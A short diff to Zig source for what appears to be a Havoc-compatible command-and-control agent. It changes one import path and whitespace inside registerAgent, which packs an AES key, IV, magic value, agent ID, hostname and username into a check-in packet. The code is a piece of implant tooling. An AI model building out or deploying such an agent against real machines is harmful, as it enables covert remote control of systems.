@@ -1,6 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const defs = @import("../definitions/definitions.zig");
 const client = @import("client.zig");
 const dbg = common.dbg;
@@ -80,12 +80,12 @@ pub fn registerAgent(allocator: std.mem.Allocator) !void {
     // AES Key(32), AES IV(16), Magic(4), DemonID(4), Hostname(Str), Username(String), ...
     try payload.appendSlice(allocator, &meta.aes_key);
     try payload.appendSlice(allocator, &meta.aes_iv);
-    
+
     // Ghi các trường kiểu int
     var buf4: [4]u8 = undefined;
     std.mem.writeInt(u32, &buf4, HAVOC_MAGIC, .little);
     try payload.appendSlice(allocator, &buf4);
-    
+
     std.mem.writeInt(u32, &buf4, meta.agent_id, .little);
     try payload.appendSlice(allocator, &buf4);
 
